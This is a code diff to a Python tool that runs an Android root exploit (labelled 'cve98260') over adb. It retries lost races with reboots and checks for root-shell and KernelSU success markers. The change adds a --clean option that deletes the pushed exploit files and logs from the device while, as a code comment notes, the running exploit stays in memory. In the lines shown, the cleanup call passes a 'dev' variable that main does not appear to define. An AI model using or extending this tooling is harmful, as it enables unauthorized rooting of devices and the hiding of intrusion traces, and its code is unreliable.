@@ -244,6 +244,17 @@ def preflight(dev):
 
 # ------------------------------------------------------------------- retry
 
+CLEAN_PATHS = (REMOTE_TIMER, REMOTE_SCRIPT,
+               REMOTE_DIR + "/ksu_stage.sh",
+               REMOTE_DIR + "/cve98260.log",
+               REMOTE_DIR + "/cve98260.run.log")
+
+
+def cleanup(dev):
+    """Remove what this tool pushed. The running exploit keeps its inode."""
+    print("[*] removing pushed files from " + REMOTE_DIR)
+    dev.sh("rm -f " + " ".join(CLEAN_PATHS), 30)
+
 SUCCESS_MARKERS = {
     "root": "ROOT_SHELL_OK",
     "fake": "KSU_LOADED",
@@ -334,6 +345,8 @@ def main():
                         help="full attempts before giving up (default 1)")
     parser.add_argument("--reboot-on-fail", action="store_true",
                         help="reboot and retry when a race is lost")
+    parser.add_argument("--clean", action="store_true",
+                        help="remove the pushed files when the run finishes")
     args = parser.parse_args()
 
     cands = adb_candidates(args.adb)
@@ -426,23 +439,34 @@ def main():
         print("[*] device still holds a parked exploit; rebooting first")
         reboot_and_wait(adb, serial)
 
-    for attempt in range(1, attempts + 1):
-        if attempts > 1:
-            print(f"=== attempt {attempt}/{attempts} ===")
-        print(f"run    : {cmd}")
-        rc, success, parked = run_once(adb, serial, cmd, args.timeout, marker)
-        if success:
-            return 0
-        if attempt == attempts:
-            return 3 if parked else (0 if rc == 0 else 1)
-        if not args.reboot_on_fail:
-            print("[!] attempt failed; rerun manually or pass --reboot-on-fail")
-            return 3 if parked else 1
-        print("[!] attempt failed; rebooting and retrying")
-        if not reboot_and_wait(adb, serial):
-            print("[!] device did not come back", file=sys.stderr)
-            return 5
-    return 1
+    result = 1
+    try:
+        for attempt in range(1, attempts + 1):
+            if attempts > 1:
+                print(f"=== attempt {attempt}/{attempts} ===")
+            print(f"run    : {cmd}")
+            rc, success, parked = run_once(adb, serial, cmd, args.timeout, marker)
+            if success:
+                result = 0
+                break
+            if attempt == attempts:
+                result = 3 if parked else (0 if rc == 0 else 1)
+                break
+            if not args.reboot_on_fail:
+                print("[!] attempt failed; rerun manually or pass --reboot-on-fail")
+                result = 3 if parked else 1
+                break
+            print("[!] attempt failed; rebooting and retrying")
+            if args.clean:
+                cleanup(dev)
+            if not reboot_and_wait(adb, serial):
+                print("[!] device did not come back", file=sys.stderr)
+                result = 5
+                break
+    finally:
+        if args.clean:
+            cleanup(dev)
+    return result
 
 
 if __name__ == "__main__":
